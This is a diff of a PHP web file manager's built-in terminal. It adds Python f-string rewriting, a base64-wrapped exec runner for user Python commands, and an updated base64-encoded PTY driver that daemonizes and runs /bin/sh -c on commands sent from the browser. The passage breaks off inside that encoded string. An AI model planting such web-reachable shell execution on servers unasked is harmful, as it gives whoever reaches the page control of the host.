@@ -928,6 +928,212 @@ function fm_owner_cell($info){
    has Python, fall back to unbuffered pipes inside the helper if /dev/ptmx is
    restricted, and fall back to a built-in pure-PHP interactive Python & shell
    engine on pure web servers where exec/proc_open are disabled. */
+@setlocale(LC_CTYPE,'C.UTF-8','en_US.UTF-8','en_GB.UTF-8','UTF-8');
+@putenv('PYTHONIOENCODING=utf-8:surrogateescape');
+@putenv('PYTHONUTF8=1');
+function fm_sh_arg($s){
+    $s=str_replace("\0",'',(string)$s);
+    if(DIRECTORY_SEPARATOR==='\\'){
+        return '"'.str_replace(['"','%','!'],['\\"','%%','^!'],$s).'"';
+    }
+    return "'".str_replace("'","'\\''",$s)."'";
+}
+function fm_py_scan_expr($body,&$i,$len){
+    $d=1;$expr='';$q='';$spec='';$conv='';$inSpec=false;
+    while($i<$len&&$d>0){
+        $c=$body[$i];
+        if($q!==''){
+            $step=($c==='\\'&&$i+1<$len)?substr($body,$i,2):$c;
+            if($c===$q&&strlen($step)===1)$q='';
+            if($inSpec)$spec.=$step;else $expr.=$step;
+            $i+=strlen($step);continue;
+        }
+        if($c==='"'||$c==="'"){$q=$c;if($inSpec)$spec.=$c;else $expr.=$c;$i++;continue;}
+        if($c==='{'||$c==='('||$c==='['){$d++;if($inSpec)$spec.=$c;else $expr.=$c;$i++;continue;}
+        if($c==='}'||$c===')'||$c===']'){
+            $d--;if($d===0){$i++;break;}
+            if($inSpec)$spec.=$c;else $expr.=$c;$i++;continue;
+        }
+        $isConv=($d===1&&!$inSpec&&$c==='!'&&$i+2<$len&&strpos('rsa',$body[$i+1])!==false&&($body[$i+2]===':'||$body[$i+2]==='}'));
+        if($isConv){$conv='!'.$body[$i+1];$i+=2;continue;}
+        if($d===1&&!$inSpec&&$c===':'){$inSpec=true;$spec=':';$i++;continue;}
+        if($inSpec)$spec.=$c;else $expr.=$c;
+        $i++;
+    }
+    return [$expr,$conv,$spec];
+}
+function fm_py_parse_fbody($body){
+    $len=strlen($body);$i=0;$tpl='';$args=[];$idx=0;
+    while($i<$len){
+        $ch=$body[$i];
+        if($ch==='{'&&$i+1<$len&&$body[$i+1]==='{'){$tpl.='{{';$i+=2;continue;}
+        if($ch==='}'&&$i+1<$len&&$body[$i+1]==='}'){$tpl.='}}';$i+=2;continue;}
+        if($ch!=='{'){$tpl.=$ch;$i++;continue;}
+        $i++;
+        [$expr,$conv,$spec]=fm_py_scan_expr($body,$i,$len);
+        $exprTrim=trim($expr);$eqPrefix='';
+        if(substr($exprTrim,-1)==='='&&!preg_match('/[=!<>]=$/',$exprTrim)){
+            $eqPrefix=$expr;$exprTrim=trim(substr($exprTrim,0,-1));
+            if($conv===''&&$spec==='')$conv='!r';
+        }
+        $tpl.=str_replace(['{','}'],['{{','}}'],$eqPrefix).'{'.$idx.$conv.$spec.'}';
+        $args[]='('.($exprTrim!==''?$exprTrim:"''").')';
+        $idx++;
+    }
+    return [$tpl,$args];
+}
+function fm_py_read_fstr($src,&$i,$len,$q){
+    $qLen=strlen($q);$body='';$brace=0;$inQ='';
+    while($i<$len){
+        if($brace===0&&substr($src,$i,$qLen)===$q){$i+=$qLen;break;}
+        $c=$src[$i];
+        if($c==='\\'&&$i+1<$len){$body.=$c.$src[$i+1];$i+=2;continue;}
+        if($inQ!==''){if($c===$inQ)$inQ='';$body.=$c;$i++;continue;}
+        if($brace>0&&($c==='"'||$c==="'")){$inQ=$c;$body.=$c;$i++;continue;}
+        if($c==='{'&&$brace===0&&$i+1<$len&&$src[$i+1]==='{'){$body.='{{';$i+=2;continue;}
+        if($c==='}'&&$brace===0&&$i+1<$len&&$src[$i+1]==='}'){$body.='}}';$i+=2;continue;}
+        if($c==='{')$brace++;
+        elseif($c==='}'&&$brace>0)$brace--;
+        $body.=$c;$i++;
+    }
+    return $body;
+}
+function fm_py_fstring_rewrite($src){
+    $len=strlen($src);$i=0;$out='';
+    while($i<$len){
+        $ch=$src[$i];
+        if($ch==='#'){
+            $nl=strpos($src,"\n",$i);
+            if($nl===false){$out.=substr($src,$i);break;}
+            $out.=substr($src,$i,$nl-$i);$i=$nl;continue;
+        }
+        $prev=($i>0)?$src[$i-1]:'';
+        $atBound=($i===0||(!preg_match('/^[a-zA-Z0-9_]$/',$prev)));
+        $fLen=0;$isRaw=false;
+        if($atBound&&($ch==='f'||$ch==='F')){
+            $isRaw=($i+1<$len&&($src[$i+1]==='r'||$src[$i+1]==='R'));
+            $fLen=$isRaw?2:1;
+        }elseif($atBound&&($ch==='r'||$ch==='R')&&$i+1<$len&&($src[$i+1]==='f'||$src[$i+1]==='F')){
+            $fLen=2;$isRaw=true;
+        }
+        $nx=($fLen>0&&$i+$fLen<$len)?$src[$i+$fLen]:'';
+        if($nx==='"'||$nx==="'"){
+            $q=($i+$fLen+2<$len&&substr($src,$i+$fLen,3)===$nx.$nx.$nx)?($nx.$nx.$nx):$nx;
+            $i+=$fLen+strlen($q);
+            $body=fm_py_read_fstr($src,$i,$len,$q);
+            [$tpl,$args]=fm_py_parse_fbody($body);
+            $pfx=$isRaw?'r':'';
+            $out.=empty($args)?($pfx.$q.$tpl.$q):('('.$pfx.$q.$tpl.$q.'.format('.implode(', ',$args).'))');
+            continue;
+        }
+        if($ch==='"'||$ch==="'"){
+            $q=($i+2<$len&&substr($src,$i,3)===$ch.$ch.$ch)?($ch.$ch.$ch):$ch;
+            $qLen=strlen($q);$out.=$q;$i+=$qLen;
+            while($i<$len){
+                if(substr($src,$i,$qLen)===$q){$out.=$q;$i+=$qLen;break;}
+                if($src[$i]==='\\'&&$i+1<$len){$out.=$src[$i].$src[$i+1];$i+=2;continue;}
+                $out.=$src[$i];$i++;
+            }
+            continue;
+        }
+        $out.=$ch;$i++;
+    }
+    return $out;
+}
+function fm_py_split_stmts($s){
+    $out=[];$cur='';$q='';$d=0;$len=strlen($s);
+    for($i=0;$i<$len;$i++){
+        $ch=$s[$i];
+        if($q!==''){
+            $cur.=$ch;
+            if($ch==='\\'&&$i+1<$len){$cur.=$s[++$i];continue;}
+            if($ch===$q)$q='';
+            continue;
+        }
+        if($ch==='"'||$ch==="'"){$q=$ch;$cur.=$ch;continue;}
+        if($ch==='('||$ch==='['||$ch==='{'){$d++;$cur.=$ch;continue;}
+        if($ch===')'||$ch===']'||$ch==='}'){$d=max(0,$d-1);$cur.=$ch;continue;}
+        if(($ch===';'||$ch==="\n")&&$d===0){
+            if(trim($cur)!=='')$out[]=rtrim($cur,"\r");
+            $cur='';continue;
+        }
+        $cur.=$ch;
+    }
+    if(trim($cur)!=='')$out[]=rtrim($cur,"\r");
+    return $out;
+}
+function fm_py_utf8_prelude(){
+    return "import sys,os,io,base64\n"
+        ."for _s in ('stdin','stdout','stderr'):\n"
+        ." _o=getattr(sys,_s,None)\n"
+        ." if _o and getattr(_o,'encoding','').lower().replace('-','')!='utf8':\n"
+        ."  try:\n"
+        ."   if hasattr(_o,'reconfigure'):_o.reconfigure(encoding='utf-8',errors='replace')\n"
+        ."   elif hasattr(_o,'detach'):setattr(sys,_s,io.TextIOWrapper(_o.detach(),encoding='utf-8',errors='replace',line_buffering=True))\n"
+        ."  except Exception:pass\n";
+}
+function fm_py_unquote_c($rest,&$inner,&$tail){
+    $rest=ltrim((string)$rest);
+    if($rest==='')return false;
+    $q=$rest[0];
+    if($q!=='"'&&$q!=="'")return false;
+    $len=strlen($rest);$i=1;$buf='';
+    while($i<$len){
+        $c=$rest[$i];
+        if($q==='"'&&$c==='\\'&&$i+1<$len){
+            $nx=$rest[$i+1];
+            if($nx==='"'||$nx==='\\'||$nx==='$'||$nx==='`')$buf.=$nx;
+            else $buf.=$c.$nx;
+            $i+=2;continue;
+        }
+        if($c===$q){
+            $inner=$buf;$tail=substr($rest,$i+1);
+            return true;
+        }
+        $buf.=$c;$i++;
+    }
+    return false;
+}
+function fm_prepare_shell_cmd($cmd,$cwd=''){
+    $cmd=trim((string)$cmd);
+    $envPfx='export PYTHONIOENCODING=utf-8:surrogateescape PYTHONUTF8=1 PYTHONUNBUFFERED=1; ';
+    if(preg_match('/^((?:sudo\s+)?(?:env\s+\S+=\S+\s+)*(?:\/[^\s]+\/)?(?:python3(?:\.\d+)?|python2?(?:\.\d+)?|py)\s+(?:-[uWiEBSsO]+\s+)*-c\s+)(.+)$/s',$cmd,$m)){
+        $inner='';$tail='';
+        if(fm_py_unquote_c($m[2],$inner,$tail)){
+            $rw=fm_py_fstring_rewrite($inner);
+            $b64=base64_encode($rw);
+            $runner=fm_py_utf8_prelude()
+                ."_src=base64.b64decode('".$b64."')\n"
+                ."if sys.version_info[0]<3:_src=b'# -*- coding: utf-8 -*-\\n'+_src\n"
+                ."exec(compile(_src,'<string>','exec'),globals())";
+            return $envPfx.$m[1].fm_sh_arg($runner).$tail;
+        }
+    }
+    if(preg_match('/^((?:sudo\s+)?(?:env\s+\S+=\S+\s+)*(?:\/[^\s]+\/)?(?:python3(?:\.\d+)?|python2?(?:\.\d+)?|py)\s+(?:-[uWiEBSsO]+\s+)*)([^\s"\'|&;\-][^\s"\'|&;]*\.py)((?:\s+.*)?)$/s',$cmd,$m)){
+        static $pyLegacy=null;
+        if($pyLegacy===null){
+            $pyBin=fm_pty_python($cwd);
+            $v=$pyBin!==''?trim(fm_pty_sh(fm_sh_arg($pyBin).' -V 2>&1')):'';
+            $pyLegacy=(bool)preg_match('/Python\s+(?:2\.|3\.[0-5]\b)/i',$v);
+        }
+        $pyHead=$m[1];$pyFile=$m[2];$pyTail=$m[3]??'';
+        $pyPath=($pyFile[0]==='/')?$pyFile:(rtrim($cwd!==''?$cwd:getcwd(),'/').'/'.preg_replace('/^\.\//','',$pyFile));
+        if($pyLegacy&&@is_file($pyPath)&&@is_readable($pyPath)&&(int)@filesize($pyPath)<=524288){
+            $raw=(string)@file_get_contents($pyPath);
+            $rw=fm_py_fstring_rewrite($raw);
+            $b64=base64_encode($rw);
+            $runner=fm_py_utf8_prelude()
+                ."__file__=sys.argv[1]\n"
+                ."del sys.argv[0]\n"
+                ."sys.path[0]=os.path.dirname(os.path.abspath(__file__))\n"
+                ."_src=base64.b64decode('".$b64."')\n"
+                ."if sys.version_info[0]<3:_src=b'# -*- coding: utf-8 -*-\\n'+_src\n"
+                ."exec(compile(_src,__file__,'exec'),globals())";
+            return $envPfx.$pyHead.'-c '.fm_sh_arg($runner).' '.fm_sh_arg($pyFile).$pyTail;
+        }
+    }
+    return $envPfx.$cmd;
+}
 function fm_pty_fn($fn){
     if(!empty($_SERVER['HTTP_X_PURE_WEB']))return false;
     if(!function_exists($fn))return false;
@@ -1012,7 +1218,7 @@ function fm_pty_python($cwd=''){
     }
     $cands[]=__DIR__.'/.local/python/bin/python3';
     $cands[]=__DIR__.'/.venv/bin/python3';
-    foreach(['/usr/bin/python3','/usr/local/bin/python3','/bin/python3','/opt/alt/python312/bin/python3','/opt/alt/python311/bin/python3','/opt/alt/python310/bin/python3','/opt/alt/python39/bin/python3','/usr/bin/python','/usr/local/bin/python'] as $fx){
+    foreach(['/usr/local/bin/python3.13','/usr/bin/python3.13','/opt/alt/python313/bin/python3','/usr/local/bin/python3.12','/usr/bin/python3.12','/opt/alt/python312/bin/python3','/usr/local/bin/python3.11','/usr/bin/python3.11','/opt/alt/python311/bin/python3','/usr/local/bin/python3.10','/usr/bin/python3.10','/opt/alt/python310/bin/python3','/usr/local/bin/python3.9','/usr/bin/python3.9','/opt/alt/python39/bin/python3','/usr/local/bin/python3.8','/usr/bin/python3.8','/opt/alt/python38/bin/python3','/usr/local/bin/python3.7','/usr/bin/python3.7','/usr/local/bin/python3.6','/usr/bin/python3.6','/usr/local/bin/python3','/usr/bin/python3','/bin/python3','/usr/local/bin/python','/usr/bin/python'] as $fx){
         $cands[]=$fx;
     }
     foreach($cands as $c){
@@ -1031,7 +1237,7 @@ function fm_pty_driver(){
     $want=@md5_file(__FILE__);
     $have=@is_file($stamp)?(string)@file_get_contents($stamp):'';
     if(@is_file($d)&&$have===(string)$want)return $d;
-    $src=(string)@base64_decode('aW1wb3J0IG9zLCBwdHksIHN5cywgc2VsZWN0LCB0aW1lLCBzaWduYWwsIGVycm5vLCBzdWJwcm9jZXNzCgpkZWYgbWFpbigpOgogICAgd29ya2Rpciwgb3V0cGF0aCwgaW5wYXRoLCBzdGF0dXNwYXRoID0gc3lzLmFyZ3ZbMTo1XQogICAgY21kID0gc3lzLmFyZ3ZbNV0KICAgIHBpZHBhdGggPSBzeXMuYXJndls2XSBpZiBsZW4oc3lzLmFyZ3YpID4gNiBlbHNlICIiCiAgICBvcGVuKGlucGF0aCwgImFiIikuY2xvc2UoKQogICAgb3BlbihvdXRwYXRoLCAiYWIiKS5jbG9zZSgpCiAgICB0cnk6CiAgICAgICAgaWYgaGFzYXR0cihvcywgImZvcmsiKToKICAgICAgICAgICAgZCA9IG9zLmZvcmsoKQogICAgICAgICAgICBpZiBkID4gMDoKICAgICAgICAgICAgICAgIGlmIHBpZHBhdGg6CiAgICAgICAgICAgICAgICAgICAgdHJ5OgogICAgICAgICAgICAgICAgICAgICAgICB3aXRoIG9wZW4ocGlkcGF0aCwgInciKSBhcyBwZjogcGYud3JpdGUoc3RyKGQpKQogICAgICAgICAgICAgICAgICAgIGV4Y2VwdCBFeGNlcHRpb246IHBhc3MKICAgICAgICAgICAgICAgIG9zLl9leGl0KDApCiAgICAgICAgICAgIHRyeTogb3Muc2V0c2lkKCkKICAgICAgICAgICAgZXhjZXB0IEV4Y2VwdGlvbjogcGFzcwogICAgZXhjZXB0IEV4Y2VwdGlvbjoKICAgICAgICBwYXNzCiAgICBpZiBwaWRwYXRoIGFuZCBub3Qgb3MucGF0aC5leGlzdHMocGlkcGF0aCk6CiAgICAgICAgdHJ5OgogICAgICAgICAgICB3aXRoIG9wZW4ocGlkcGF0aCwgInciKSBhcyBwZjogcGYud3JpdGUoc3RyKG9zLmdldHBpZCgpKSkKICAgICAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCiAgICB0cnk6IHNpZ25hbC5zaWduYWwoc2lnbmFsLlNJR0hVUCwgc2lnbmFsLlNJR19JR04pCiAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCiAgICB0cnk6CiAgICAgICAgZG4gPSBvcy5vcGVuKCIvZGV2L251bGwiLCBvcy5PX1JEV1IpCiAgICAgICAgZm9yIGZkMCBpbiAoMCwgMSwgMik6CiAgICAgICAgICAgIHRyeTogb3MuZHVwMihkbiwgZmQwKQogICAgICAgICAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCiAgICAgICAgaWYgZG4gPiAyOiBvcy5jbG9zZShkbikKICAgICAgICB0cnk6IG9zLmNsb3NlcmFuZ2UoMywgMTAyNCkKICAgICAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCiAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCgogICAgZGVmIHN0YXR1cyhzKToKICAgICAgICB0cnk6CiAgICAgICAgICAgIHdpdGggb3BlbihzdGF0dXNwYXRoLCAidyIpIGFzIGY6IGYud3JpdGUocykKICAgICAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCgogICAgZW52ID0gb3MuZW52aXJvbi5jb3B5KCkKICAgIGVudlsiUFlUSE9OVU5CVUZGRVJFRCJdID0gIjEiCiAgICBlbnZbIlRFUk0iXSA9ICJkdW1iIgogICAgZW52WyJQWVRIT05fQkFTSUNfUkVQTCJdID0gIjEiCiAgICBlbnZbIk5PX0NPTE9SIl0gPSAiMSIKICAgIGV4dHJhX3BhdGhzID0gWwogICAgICAgIG9zLnBhdGguam9pbih3b3JrZGlyLCAiLmxvY2FsIiwgInB5dGhvbiIsICJiaW4iKSwKICAgICAgICBvcy5wYXRoLmV4cGFuZHVzZXIoIn4vLmxvY2FsL3B5dGhvbi9iaW4iKSwKICAgICAgICBvcy5wYXRoLmV4cGFuZHVzZXIoIn4vLmxvY2FsL2JpbiIpLAogICAgICAgICIvdXNyL2xvY2FsL3NiaW4iLCAiL3Vzci9sb2NhbC9iaW4iLCAiL3Vzci9zYmluIiwgIi91c3IvYmluIiwgIi9zYmluIiwgIi9iaW4iCiAgICBdCiAgICBlbnZbIlBBVEgiXSA9ICI6Ii5qb2luKGV4dHJhX3BhdGhzKSArICI6IiArIGVudi5nZXQoIlBBVEgiLCAiIikKCiAgICB1c2VfcHR5ID0gVHJ1ZQogICAgcGlkID0gLTEKICAgIGZkID0gLTEKICAgIHByb2MgPSBOb25lCiAgICB0cnk6CiAgICAgICAgcGlkLCBmZCA9IHB0eS5mb3JrKCkKICAgICAgICBpZiBwaWQgPT0gMDoKICAgICAgICAgICAgdHJ5OiBvcy5jaGRpcih3b3JrZGlyKQogICAgICAgICAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCiAgICAgICAgICAgIG9zLmVudmlyb24udXBkYXRlKGVudikKICAgICAgICAgICAgb3MuZXhlY3ZwKCIvYmluL3NoIiwgWyJzaCIsICItYyIsIGNtZF0pCiAgICAgICAgICAgIG9zLl9leGl0KDEyNykKICAgIGV4Y2VwdCBFeGNlcHRpb246CiAgICAgICAgdXNlX3B0eSA9IEZhbHNlCiAgICAgICAgdHJ5OgogICAgICAgICAgICBwcm9jID0gc3VicHJvY2Vzcy5Qb3BlbigKICAgICAgICAgICAgICAgIFsiL2Jpbi9zaCIsICItYyIsIGNtZF0sCiAgICAgICAgICAgICAgICBzdGRpbj1zdWJwcm9jZXNzLlBJUEUsIHN0ZG91dD1zdWJwcm9jZXNzLlBJUEUsIHN0ZGVycj1zdWJwcm9jZXNzLlNURE9VVCwKICAgICAgICAgICAgICAgIGN3ZD13b3JrZGlyIGlmIG9zLnBhdGguaXNkaXIod29ya2RpcikgZWxzZSBOb25lLAogICAgICAgICAgICAgICAgZW52PWVudiwgYnVmc2l6ZT0wLCBjbG9zZV9mZHM9VHJ1ZSwgcHJlZXhlY19mbj0gZ2V0YXR0cihvcywgInNldHNpZCIsIE5vbmUpCiAgICAgICAgICAgICkKICAgICAgICAgICAgcGlkID0gcHJvYy5waWQKICAgICAgICAgICAgZmQgPSBwcm9jLnN0ZG91dC5maWxlbm8oKQogICAgICAgIGV4Y2VwdCBFeGNlcHRpb24gYXMgZToKICAgICAgICAgICAgd2l0aCBvcGVuKG91dHBhdGgsICJhYiIsIGJ1ZmZlcmluZz0wKSBhcyBvdXQ6CiAgICAgICAgICAgICAgICBvdXQud3JpdGUoKCJFcnJvciBzdGFydGluZyBwcm9jZXNzOiAlc1xuIiAlIGUpLmVuY29kZSgidXRmLTgiLCAicmVwbGFjZSIpKQogICAgICAgICAgICBzdGF0dXMoImV4aXQ6MSIpCiAgICAgICAgICAgIHJldHVybgoKICAgIGRlZiBzdG9wX2NoaWxkKHNpZ251bSwgZnJhbWUpOgogICAgICAgIHRyeTogb3Mua2lsbHBnKHBpZCwgc2lnbmFsLlNJR1RFUk0pCiAgICAgICAgZXhjZXB0IEV4Y2VwdGlvbjoKICAgICAgICAgICAgdHJ5OiBvcy5raWxsKHBpZCwgc2lnbmFsLlNJR1RFUk0pCiAgICAgICAgICAgIGV4Y2VwdCBFeGNlcHRpb246IHBhc3MKICAgICAgICBzdGF0dXMoImV4aXQ6MTMwIikKICAgICAgICBvcy5fZXhpdCgwKQoKICAgIHRyeToKICAgICAgICBzaWduYWwuc2lnbmFsKHNpZ25hbC5TSUdURVJNLCBzdG9wX2NoaWxkKQogICAgICAgIHNpZ25hbC5zaWduYWwoc2lnbmFsLlNJR0lOVCwgc3RvcF9jaGlsZCkKICAgIGV4Y2VwdCBFeGNlcHRpb246IHBhc3MKCiAgICBzdGF0dXMoInJ1bm5pbmciKQogICAgaW5vZmYgPSAwCiAgICBvdXQgPSBvcGVuKG91dHBhdGgsICJhYiIsIGJ1ZmZlcmluZz0wKQogICAgY2hpbGRfYWxpdmUgPSBUcnVlCiAgICBsYXN0X2FjdCA9IHRpbWUudGltZSgpCiAgICB3aGlsZSBjaGlsZF9hbGl2ZToKICAgICAgICBpZiB0aW1lLnRpbWUoKSAtIGxhc3RfYWN0ID4gOTAwOgogICAgICAgICAgICBzdG9wX2NoaWxkKDE1LCBOb25lKQogICAgICAgICAgICBicmVhawogICAgICAgIHIsIF8sIF8gPSBzZWxlY3Quc2VsZWN0KFtmZF0sIFtdLCBbXSwgMC4wNCkKICAgICAgICBpZiByOgogICAgICAgICAgICB0cnk6IGNodW5rID0gb3MucmVhZChmZCwgODE5MikKICAgICAgICAgICAgZXhjZXB0IE9TRXJyb3I6IGNodW5rID0gYiIiCiAgICAgICAgICAgIGlmIG5vdCBjaHVuazoKICAgICAgICAgICAgICAgIGNoaWxkX2FsaXZlID0gRmFsc2UKICAgICAgICAgICAgZWxzZToKICAgICAgICAgICAgICAgIG91dC53cml0ZShjaHVuaykKICAgICAgICAgICAgICAgIGxhc3RfYWN0ID0gdGltZS50aW1lKCkKICAgICAgICB0cnk6IHN6ID0gb3MucGF0aC5nZXRzaXplKGlucGF0aCkKICAgICAgICBleGNlcHQgT1NFcnJvcjogc3ogPSAwCiAgICAgICAgaWYgc3ogPiBpbm9mZjoKICAgICAgICAgICAgd2l0aCBvcGVuKGlucGF0aCwgInJiIikgYXMgZjoKICAgICAgICAgICAgICAgIGYuc2Vlayhpbm9mZikKICAgICAgICAgICAgICAgIGRhdGEgPSBmLnJlYWQoKQogICAgICAgICAgICAgICAgaW5vZmYgKz0gbGVuKGRhdGEpCiAgICAgICAgICAgIGxhc3RfYWN0ID0gdGltZS50aW1lKCkKICAgICAgICAgICAgaWYgdXNlX3B0eToKICAgICAgICAgICAgICAgIHRyeTogb3Mud3JpdGUoZmQsIGRhdGEpCiAgICAgICAgICAgICAgICBleGNlcHQgT1NFcnJvcjogcGFzcwogICAgICAgICAgICBlbHNlOgogICAgICAgICAgICAgICAgaWYgYiJceDAzIiBpbiBkYXRhOgogICAgICAgICAgICAgICAgICAgIHN0b3BfY2hpbGQoMiwgTm9uZSkKICAgICAgICAgICAgICAgICAgICBicmVhawogICAgICAgICAgICAgICAgb3V0LndyaXRlKGRhdGEucmVwbGFjZShiIlxuIiwgYiJcclxuIikpCiAgICAgICAgICAgICAgICB0cnk6CiAgICAgICAgICAgICAgICAgICAgcHJvYy5zdGRpbi53cml0ZShkYXRhKQogICAgICAgICAgICAgICAgICAgIHByb2Muc3RkaW4uZmx1c2goKQogICAgICAgICAgICAgICAgZXhjZXB0IEV4Y2VwdGlvbjogcGFzcwogICAgICAgIGlmIGNoaWxkX2FsaXZlOgogICAgICAgICAgICBpZiB1c2VfcHR5OgogICAgICAgICAgICAgICAgdHJ5OgogICAgICAgICAgICAgICAgICAgIGlmIG9zLndhaXRwaWQocGlkLCBvcy5XTk9IQU5HKVswXTogY2hpbGRfYWxpdmUgPSBGYWxzZQogICAgICAgICAgICAgICAgZXhjZXB0IE9TRXJyb3I6IGNoaWxkX2FsaXZlID0gRmFsc2UKICAgICAgICAgICAgZWxzZToKICAgICAgICAgICAgICAgIGlmIHByb2MucG9sbCgpIGlzIG5vdCBOb25lOiBjaGlsZF9hbGl2ZSA9IEZhbHNlCgogICAgZm9yIF8gaW4gcmFuZ2UoNDApOgogICAgICAgIHIsIF8sIF8gPSBzZWxlY3Quc2VsZWN0KFtmZF0sIFtdLCBbXSwgMC4wMykKICAgICAgICBpZiBub3QgcjogYnJlYWsKICAgICAgICB0cnk6IGNodW5rID0gb3MucmVhZChmZCwgODE5MikKICAgICAgICBleGNlcHQgT1NFcnJvcjogYnJlYWsKICAgICAgICBpZiBub3QgY2h1bms6IGJyZWFrCiAgICAgICAgb3V0LndyaXRlKGNodW5rKQogICAgY29kZSA9IDAKICAgIGlmIHVzZV9wdHk6CiAgICAgICAgdHJ5OgogICAgICAgICAgICBfLCBzdCA9IG9zLndhaXRwaWQocGlkLCAwKQogICAgICAgICAgICBjb2RlID0gKHN0ID4+IDgpIGlmIHN0IGVsc2UgMAogICAgICAgIGV4Y2VwdCBPU0Vycm9yOiBjb2RlID0gMAogICAgZWxzZToKICAgICAgICB0cnk6IGNvZGUgPSBwcm9jLndhaXQoKSBvciAwCiAgICAgICAgZXhjZXB0IEV4Y2VwdGlvbjogY29kZSA9IDAKICAgIHN0YXR1cygiZXhpdDolZCIgJSBjb2RlKQoKbWFpbigpCg==');
+    $src=(string)@base64_decode('aW1wb3J0IG9zLCBwdHksIHN5cywgc2VsZWN0LCB0aW1lLCBzaWduYWwsIGVycm5vLCBzdWJwcm9jZXNzCgpkZWYgbWFpbigpOgogICAgd29ya2Rpciwgb3V0cGF0aCwgaW5wYXRoLCBzdGF0dXNwYXRoID0gc3lzLmFyZ3ZbMTo1XQogICAgY21kID0gc3lzLmFyZ3ZbNV0KICAgIHBpZHBhdGggPSBzeXMuYXJndls2XSBpZiBsZW4oc3lzLmFyZ3YpID4gNiBlbHNlICIiCiAgICBvcGVuKGlucGF0aCwgImFiIikuY2xvc2UoKQogICAgb3BlbihvdXRwYXRoLCAiYWIiKS5jbG9zZSgpCiAgICB0cnk6CiAgICAgICAgaWYgaGFzYXR0cihvcywgImZvcmsiKToKICAgICAgICAgICAgZCA9IG9zLmZvcmsoKQogICAgICAgICAgICBpZiBkID4gMDoKICAgICAgICAgICAgICAgIGlmIHBpZHBhdGg6CiAgICAgICAgICAgICAgICAgICAgdHJ5OgogICAgICAgICAgICAgICAgICAgICAgICB3aXRoIG9wZW4ocGlkcGF0aCwgInciKSBhcyBwZjogcGYud3JpdGUoc3RyKGQpKQogICAgICAgICAgICAgICAgICAgIGV4Y2VwdCBFeGNlcHRpb246IHBhc3MKICAgICAgICAgICAgICAgIG9zLl9leGl0KDApCiAgICAgICAgICAgIHRyeTogb3Muc2V0c2lkKCkKICAgICAgICAgICAgZXhjZXB0IEV4Y2VwdGlvbjogcGFzcwogICAgZXhjZXB0IEV4Y2VwdGlvbjoKICAgICAgICBwYXNzCiAgICBpZiBwaWRwYXRoIGFuZCBub3Qgb3MucGF0aC5leGlzdHMocGlkcGF0aCk6CiAgICAgICAgdHJ5OgogICAgICAgICAgICB3aXRoIG9wZW4ocGlkcGF0aCwgInciKSBhcyBwZjogcGYud3JpdGUoc3RyKG9zLmdldHBpZCgpKSkKICAgICAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCiAgICB0cnk6IHNpZ25hbC5zaWduYWwoc2lnbmFsLlNJR0hVUCwgc2lnbmFsLlNJR19JR04pCiAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCiAgICB0cnk6CiAgICAgICAgZG4gPSBvcy5vcGVuKCIvZGV2L251bGwiLCBvcy5PX1JEV1IpCiAgICAgICAgZm9yIGZkMCBpbiAoMCwgMSwgMik6CiAgICAgICAgICAgIHRyeTogb3MuZHVwMihkbiwgZmQwKQogICAgICAgICAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCiAgICAgICAgaWYgZG4gPiAyOiBvcy5jbG9zZShkbikKICAgICAgICB0cnk6IG9zLmNsb3NlcmFuZ2UoMywgMTAyNCkKICAgICAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCiAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCgogICAgZGVmIHN0YXR1cyhzKToKICAgICAgICB0cnk6CiAgICAgICAgICAgIHdpdGggb3BlbihzdGF0dXNwYXRoLCAidyIpIGFzIGY6IGYud3JpdGUocykKICAgICAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCgogICAgZW52ID0gb3MuZW52aXJvbi5jb3B5KCkKICAgIGVudlsiUFlUSE9OVU5CVUZGRVJFRCJdID0gIjEiCiAgICBlbnZbIlBZVEhPTklPRU5DT0RJTkciXSA9ICJ1dGYtODpzdXJyb2dhdGVlc2NhcGUiCiAgICBlbnZbIlBZVEhPTlVURjgiXSA9ICIxIgogICAgZW52WyJURVJNIl0gPSAiZHVtYiIKICAgIGVudlsiUFlUSE9OX0JBU0lDX1JFUEwiXSA9ICIxIgogICAgZW52WyJOT19DT0xPUiJdID0gIjEiCiAgICBleHRyYV9wYXRocyA9IFsKICAgICAgICBvcy5wYXRoLmpvaW4od29ya2RpciwgIi5sb2NhbCIsICJweXRob24iLCAiYmluIiksCiAgICAgICAgb3MucGF0aC5leHBhbmR1c2VyKCJ+Ly5sb2NhbC9weXRob24vYmluIiksCiAgICAgICAgb3MucGF0aC5leHBhbmR1c2VyKCJ+Ly5sb2NhbC9iaW4iKSwKICAgICAgICAiL3Vzci9sb2NhbC9zYmluIiwgIi91c3IvbG9jYWwvYmluIiwgIi91c3Ivc2JpbiIsICIvdXNyL2JpbiIsICIvc2JpbiIsICIvYmluIgogICAgXQogICAgZW52WyJQQVRIIl0gPSAiOiIuam9pbihleHRyYV9wYXRocykgKyAiOiIgKyBlbnYuZ2V0KCJQQVRIIiwgIiIpCgogICAgdXNlX3B0eSA9IFRydWUKICAgIHBpZCA9IC0xCiAgICBmZCA9IC0xCiAgICBwcm9jID0gTm9uZQogICAgdHJ5OgogICAgICAgIHBpZCwgZmQgPSBwdHkuZm9yaygpCiAgICAgICAgaWYgcGlkID09IDA6CiAgICAgICAgICAgIHRyeTogb3MuY2hkaXIod29ya2RpcikKICAgICAgICAgICAgZXhjZXB0IEV4Y2VwdGlvbjogcGFzcwogICAgICAgICAgICBvcy5lbnZpcm9uLnVwZGF0ZShlbnYpCiAgICAgICAgICAgIG9zLmV4ZWN2cCgiL2Jpbi9zaCIsIFsic2giLCAiLWMiLCBjbWRdKQogICAgICAgICAgICBvcy5fZXhpdCgxMjcpCiAgICBleGNlcHQgRXhjZXB0aW9uOgogICAgICAgIHVzZV9wdHkgPSBGYWxzZQogICAgICAgIHRyeToKICAgICAgICAgICAgcHJvYyA9IHN1YnByb2Nlc3MuUG9wZW4oCiAgICAgICAgICAgICAgICBbIi